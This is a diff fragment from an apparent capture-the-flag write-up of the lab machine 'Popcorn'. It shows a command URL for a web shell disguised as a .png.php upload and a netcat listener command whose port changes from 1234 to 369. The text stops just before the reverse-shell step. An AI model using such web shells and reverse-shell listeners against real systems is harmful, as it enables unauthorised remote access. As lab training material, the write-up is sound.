@@ -88,7 +88,7 @@ http://popcorn.htb/torrent/upload/writeup.png.php?cmd=<command>
 Start a listener locally:
 
 ```bash
-nc -nvlp 1234
+nc -nvlp 369
 ```
 
 Trigger a reverse shell via the web shell:
